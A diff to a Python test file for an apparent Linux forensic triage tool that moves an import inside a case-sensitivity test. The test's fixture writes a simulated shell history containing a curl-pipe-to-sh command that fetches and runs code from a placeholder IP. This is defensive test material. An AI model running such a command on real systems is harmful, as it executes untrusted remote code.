@@ -15,7 +15,6 @@ from rapidtriage.artifacts.linux import (
     auth_log_risk_flags,
     parse_auth_log_line,
 )
-from rapidtriage.artifacts.linux_units import in_root
 from tests.test_journald import make_journal
 
 
@@ -89,6 +88,8 @@ class ExactNameTests(_Evidence):
     """R-04: a link or a passwd home differing only in case from an evidence folder is not that folder."""
 
     def test_wrong_case_link_and_home(self) -> None:
+        from rapidtriage.artifacts.linux_units import in_root
+
         write(self.root / "etc/passwd", "root:x:0:0:root:/root:/bin/bash\nwww:x:33:33::/Var/WWW:/bin/bash\n")
         write(self.root / "var/www/.bash_history", "curl http://198.51.100.1/x | sh\n")
         write(self.root / "opt/app/app.service", "[Service]\nExecStart=/opt/app/run\n")
